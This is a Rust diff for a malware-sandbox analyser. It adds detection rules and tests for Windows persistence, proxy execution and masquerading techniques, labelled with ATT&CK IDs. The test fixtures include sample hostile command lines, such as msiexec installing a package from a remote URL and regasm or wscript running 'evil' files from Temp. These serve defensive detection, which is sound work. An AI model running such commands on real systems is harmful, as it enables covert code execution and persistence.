@@ -112,6 +112,7 @@ pub(super) fn analyze_with_connections(
     office_children(&mut findings, &mut seen, processes, &scope);
     encoded_powershell(&mut findings, &mut seen, processes, &scope);
     command_lines(&mut findings, &mut seen, processes, &scope);
+    masquerading(&mut findings, &mut seen, etw_events, &scope);
     network_behavior(
         &mut findings,
         &mut seen,
@@ -272,6 +273,19 @@ fn classify_persistence_key(detail: &str) -> Option<(&'static str, &'static str)
     }
     if lower.contains("\\clsid\\") && has_key_path(&lower, "\\inprocserver32") {
         return Some(("T1546.015", "COM InprocServer32 hijack"));
+    }
+    if lower.contains("\\microsoft\\windows nt\\")
+        && has_key_path(&lower, "\\currentversion\\windows\\appinit_dlls")
+    {
+        return Some(("T1546.010", "AppInit DLL persistence"));
+    }
+    if has_key_path(&lower, "\\microsoft\\netsh") {
+        return Some(("T1546.007", "Netsh helper DLL"));
+    }
+    if has_key_path(&lower, "\\control\\lsa\\security packages")
+        || has_key_path(&lower, "\\control\\lsa\\authentication packages")
+    {
+        return Some(("T1547.005", "Security Support Provider"));
     }
     if lower.contains("\\system\\currentcontrolset\\services\\")
         || lower.contains("\\system\\controlset001\\services\\")
@@ -514,6 +528,45 @@ fn command_lines(
                 detail.clone(),
             );
         }
+        // Proxy execution through installers and the .NET registration tools.
+        // The signed binary is only evidence when it runs user-supplied content
+        // or a remote package; the system locations are normal admin traffic.
+        if name == "msiexec.exe" && (has_url(&lower) || is_user_writable_path(&lower)) {
+            push(
+                findings,
+                seen,
+                "T1218.007",
+                "Msiexec proxy execution",
+                detail.clone(),
+            );
+        }
+        if name == "installutil.exe" && is_user_writable_path(&lower) {
+            push(
+                findings,
+                seen,
+                "T1218.004",
+                "InstallUtil proxy execution",
+                detail.clone(),
+            );
+        }
+        if (name == "regasm.exe" || name == "regsvcs.exe") && is_user_writable_path(&lower) {
+            push(
+                findings,
+                seen,
+                "T1218.009",
+                "Regasm/Regsvcs proxy execution",
+                detail.clone(),
+            );
+        }
+        if (name == "wscript.exe" || name == "cscript.exe") && is_user_writable_path(&lower) {
+            push(
+                findings,
+                seen,
+                "T1059.005",
+                "Windows Script Host script",
+                detail.clone(),
+            );
+        }
 
         // Ingress tool transfer and BITS jobs.
         let certutil_download = name == "certutil.exe"
@@ -663,6 +716,59 @@ fn command_lines(
 
 fn is_powershell(name: &str) -> bool {
     name == "powershell.exe" || name == "pwsh.exe"
+}
+
+/// Core Windows process names belong in the system directories. A copy running
+/// from a user folder is matching a legitimate name from the wrong location.
+fn masquerading(
+    findings: &mut Vec<BehaviorFinding>,
+    seen: &mut HashSet<String>,
+    etw_events: &[SandboxEtwEvent],
+    scope: &HashSet<u32>,
+) {
+    const SYSTEM_IMAGES: &[&str] = &[
+        "svchost.exe",
+        "lsass.exe",
+        "csrss.exe",
+        "services.exe",
+        "winlogon.exe",
+        "smss.exe",
+        "wininit.exe",
+        "spoolsv.exe",
+        "conhost.exe",
+    ];
+    for event in etw_events {
+        if !event_in_scope(event, scope) || event.kind != "process-start" {
+            continue;
+        }
+        let path = event.detail.trim_matches('"');
+        let name = std::path::Path::new(path)
+            .file_name()
+            .and_then(|name| name.to_str())
+            .unwrap_or("")
+            .to_ascii_lowercase();
+        if !SYSTEM_IMAGES.contains(&name.as_str()) {
+            continue;
+        }
+        let lower = path.to_ascii_lowercase();
+        if lower.contains(r"\windows\system32\")
+            || lower.contains(r"\windows\syswow64\")
+            || lower.contains(r"\windows\winsxs\")
+        {
+            continue;
+        }
+        let pid = event
+            .pid
+            .map(|pid| format!(" (pid {pid})"))
+            .unwrap_or_default();
+        push(
+            findings,
+            seen,
+            "T1036.005",
+            "Masquerading system binary",
+            format!("{path}{pid}"),
+        );
+    }
 }
 
 fn has_switch(command: &str, name: &str) -> bool {
@@ -2505,6 +2611,120 @@ mod tests {
                 101,
                 r"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26100.4-0\MpOAV.dll",
             ),
+        ];
+
+        let findings = analyze(&processes, Some(100), &events, &[], &[], &[]);
+
+        assert!(findings.is_empty(), "{findings:?}");
+    }
+
+    #[test]
+    fn phase_two_execution_and_persistence_are_described() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "msiexec.exe",
+                Some("msiexec.exe /i http://example.test/a.msi /qn"),
+            ),
+            process(
+                102,
+                100,
+                "installutil.exe",
+                Some(r"installutil.exe /logfile= C:\Users\a\AppData\Local\Temp\evil.dll"),
+            ),
+            process(
+                103,
+                100,
+                "regasm.exe",
+                Some(r"regasm.exe C:\Users\a\AppData\Local\Temp\evil.dll"),
+            ),
+            process(
+                104,
+                100,
+                "wscript.exe",
+                Some(r"wscript.exe //B C:\Users\a\AppData\Local\Temp\evil.vbs"),
+            ),
+        ];
+        let events = vec![
+            etw(
+                "registry-set",
+                101,
+                r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows\AppInit_DLLs",
+            ),
+            etw(
+                "registry-set",
+                101,
+                r"HKLM\SOFTWARE\Microsoft\NetSh\vcdprobe",
+            ),
+            etw(
+                "registry-set",
+                101,
+                r"HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Security Packages",
+            ),
+            etw(
+                "process-start",
+                105,
+                r"C:\Users\a\AppData\Local\Temp\svchost.exe",
+            ),
+        ];
+
+        let findings = analyze(&processes, Some(100), &events, &[], &[], &[]);
+        let techniques = techniques(&findings);
+
+        for technique in [
+            "T1218.007",
+            "T1218.004",
+            "T1218.009",
+            "T1059.005",
+            "T1546.010",
+            "T1546.007",
+            "T1547.005",
+            "T1036.005",
+        ] {
+            assert!(
+                techniques.contains(&technique),
+                "{technique} missing: {findings:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn phase_two_rules_ignore_system_locations_and_benign_tools() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "msiexec.exe",
+                Some(r"msiexec.exe /i C:\Program Files\App\a.msi /qn"),
+            ),
+            process(
+                102,
+                100,
+                "installutil.exe",
+                Some(r"installutil.exe C:\Program Files\App\a.dll"),
+            ),
+            process(
+                103,
+                100,
+                "regasm.exe",
+                Some(r"regasm.exe C:\Program Files\App\a.dll"),
+            ),
+        ];
+        let events = vec![
+            etw(
+                "registry-set",
+                100,
+                r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows\AppInit_DLLsBackup",
+            ),
+            etw(
+                "registry-set",
+                100,
+                r"HKLM\SOFTWARE\Microsoft\NetShell\vcdprobe",
+            ),
+            etw("process-start", 101, r"C:\Windows\System32\svchost.exe"),
         ];
 
         let findings = analyze(&processes, Some(100), &events, &[], &[], &[]);
